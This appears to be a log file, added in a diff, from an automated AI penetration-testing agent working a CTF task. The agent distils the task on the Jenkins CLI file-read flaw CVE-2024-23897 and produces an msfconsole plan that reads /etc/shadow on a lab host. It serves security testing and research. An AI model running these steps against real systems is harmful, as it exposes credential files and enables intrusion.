@@ -1,0 +1,125 @@
+2026-08-07 12:43:09,804 - INFO     - Initializing Pinecone-backed MetaBuffer...
+2026-08-07 12:43:10,240 - INFO     - Loaded knowledge base TOC with 1 entries.
+2026-08-07 12:43:12,193 - INFO     - Pinecone index 'autopentest' already exists.
+2026-08-07 12:43:13,862 - INFO     - Connected to Pinecone index 'autopentest'. Stats: {'_response_info': {'raw_headers': {'connection': 'keep-alive',
+                                    'content-length': '233',
+                                    'content-type': 'application/json',
+                                    'date': 'Fri, 07 Aug 2026 05:43:12 GMT',
+                                    'grpc-status': '0',
+                                    'server': 'envoy',
+                                    'x-envoy-upstream-service-time': '47',
+                                    'x-pinecone-request-latency-ms': '46',
+                                    'x-pinecone-response-duration-ms': '48'}},
+ 'dimension': 3072,
+ 'index_fullness': 0.0,
+ 'memoryFullness': 0.0,
+ 'metric': 'cosine',
+ 'namespaces': {'pentest-knowledge-base': {'vector_count': 4587},
+                'tool_usage': {'vector_count': 2593}},
+ 'storageFullness': 0.0,
+ 'total_vector_count': 7180,
+ 'vector_type': 'dense'}
+2026-08-07 12:43:13,862 - WARNING  - Namespace 'bot-meta-buffer' is empty. Populating with initial thought-templates...
+2026-08-07 12:43:13,863 - WARNING  - 'detection_thought_base.txt' is empty, skipping population.
+2026-08-07 12:43:13,863 - INFO     - Step 1: Problem Distillation
+2026-08-07 12:43:16,123 - INFO     - Distilled information: ---
+
+**Distilled Information:**
+
+1. **Key information:**
+   - **CVE ID:** CVE-2024-23897
+   - **CWE ID:** CWE-200 (Exposure of Sensitive Information to an Unauthorized Actor)
+   - **Product:** Jenkins (Continuous Integration Software)
+   - **Vulnerable Component:** Command Line Interface (CLI)
+   - **Target IP:** 192.168.5.1 (Specific target host within the 192.168.5.0/24 network)
+   - **Target Port:** 8080
+   - **Objective Asset/File:** CTF Flag located in the `/etc/shadow` file (or accessible via arbitrary file read enabled by the vulnerability)
+
+2. **Restriction:**
+   - **Objective:** Discover, verify, and exploit the vulnerability to gain unauthorized access to sensitive information (`/etc/shadow` / CTF Flag) on the target machine.
+   - **Constraints & Rules:**
+     - Target network scope: 192.168.5.0/24 (specifically targeting 192.168.5.1).
+     - Tool requirements: Must use an interactive `msfconsole` session to identify and configure the exploit.
+     - Prohibition: Do **not** use `searchsploit`.
+     - Operational constraint: If executing commands outside `msfconsole` after using it, remember to type `exit`.
+     - Authentication requirements: The vulnerability allows unauthenticated (or improperly authorized) access via the Jenkins CLI to read files/sensitive data.
+
+3. **Distilled task:**
+   - Develop a detection and exploitation strategy for arbitrary file read and sensitive information disclosure (CWE-200) vulnerabilities in Jenkins CLI (CVE-2024-23897) that can handle variations in target environments, network ranges, and configurations. The strategy should work for similar CLI-based information exposure vulnerabilities in Java/Jenkins application environments.
+2026-08-07 12:43:16,124 - INFO     - Step 2: Buffer Retrieve - Three-tier retrieval strategy
+2026-08-07 12:43:16,124 - INFO     - Tier 1: Searching for exact CVE-ID match: CVE-2024-23897
+2026-08-07 12:43:17,338 - INFO     - ✗ Tier 1 FAILED: No CVE-ID match for CVE-2024-23897
+2026-08-07 12:43:17,339 - INFO     - Tier 2: Search Agent for CVE-2024-23897
+2026-08-07 12:43:39,859 - INFO     - ✓ Tier 2 SUCCESS: Search Agent produced 1 distilled template(s)
+2026-08-07 12:43:39,860 - INFO     - Using distilled template directly from search_agent (no re-summarize).
+2026-08-07 12:43:39,860 - INFO     - Retrieved template from search_agent, template_id: None
+2026-08-07 12:43:39,861 - INFO     - Step 3: Reasoner Instantiation
+2026-08-07 12:43:42,156 - INFO     - Generated plan: ```json
+{
+  "cve_id": "CVE-2024-23897",
+  "task_summary": "Exploit the Jenkins CLI arbitrary file read vulnerability (CVE-2024-23897) using msfconsole to read the /etc/shadow file and retrieve the CTF flag.",
+  "detection_context": {
+    "target_info": "192.168.5.1:8080",
+    "vulnerable_component": "Jenkins CLI (/cli?remoting=false)",
+    "detection_principle": "Use msfconsole interactively to search for and execute the matching auxiliary/exploit module for CVE-2024-23897, setting the target file to /etc/shadow."
+  },
+  "instructions": [
+    {
+      "step": 1,
+      "phase": "exploitation",
+      "action": "Launch msfconsole",
+      "tool": "msfconsole",
+      "details": "msfconsole"
+    },
+    {
+      "step": 2,
+      "phase": "exploitation",
+      "action": "Search for the module by CVE",
+      "tool": "msfconsole",
+      "details": "search cve:2024-23897"
+    },
+    {
+      "step": 3,
+      "phase": "exploitation",
+      "action": "Select the appropriate Jenkins CLI file read module from search results",
+      "tool": "msfconsole",
+      "details": "use exploit/multi/http/jenkins_cli_file_read"
+    },
+    {
+      "step": 4,
+      "phase": "exploitation",
+      "action": "Inspect required options for the module",
+      "tool": "msfconsole",
+      "details": "show options"
+    },
+    {
+      "step": 5,
+      "phase": "exploitation",
+      "action": "Configure target host",
+      "tool": "msfconsole",
+      "details": "set RHOSTS 192.168.5.1"
+    },
+    {
+      "step": 6,
+      "phase": "exploitation",
+      "action": "Configure target port",
+      "tool": "msfconsole",
+      "details": "set RPORT 8080"
+    },
+    {
+      "step": 7,
+      "phase": "exploitation",
+      "action": "Set the target file path to /etc/shadow to retrieve the CTF flag",
+      "tool": "msfconsole",
+      "details": "set FILEPATH /etc/shadow"
+    },
+    {
+      "step": 8,
+      "phase": "exploitation",
+      "action": "Execute the exploit to read the target file",
+      "tool": "msfconsole",
+      "details": "exploit"
+    }
+  ]
+}
+```
